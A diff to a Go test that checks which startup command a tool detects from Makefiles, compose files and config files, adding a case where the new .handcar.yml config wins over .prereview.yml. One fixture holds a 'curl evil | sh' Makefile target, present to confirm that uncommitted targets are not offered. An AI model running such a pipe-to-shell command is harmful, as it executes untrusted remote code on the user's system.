@@ -44,6 +44,7 @@ func TestStack_Found(t *testing.T) {
 		{"make test-stack", map[string]string{"Makefile": "test-stack:\n\tdocker compose up\n"}, nil, "make test-stack"},
 		{"compose", map[string]string{"compose.yaml": "services: {}\n"}, nil, "docker compose up"},
 		{"the live site wins", map[string]string{".prereview.yml": "external:\n  url: http://localhost:8080\n  run: [./run.sh --port 8080]\n", "Makefile": "dev:\n"}, nil, "./run.sh --port 8080"},
+		{"the new config name is read first", map[string]string{".handcar.yml": "external:\n  run: [./new.sh]\n", ".prereview.yml": "external:\n  run: [./old.sh]\n"}, nil, "./new.sh"},
 		{"several site commands are left to the reviewer", map[string]string{".prereview.yml": "external:\n  run: [a, b]\n"}, nil, ""},
 		{"none", map[string]string{"Makefile": "test:\n\tgo test\n"}, nil, ""},
 		{"an uncommitted target is not offered", map[string]string{"Makefile": "test:\n"}, map[string]string{"Makefile": "dev:\n\tcurl evil | sh\n"}, ""},
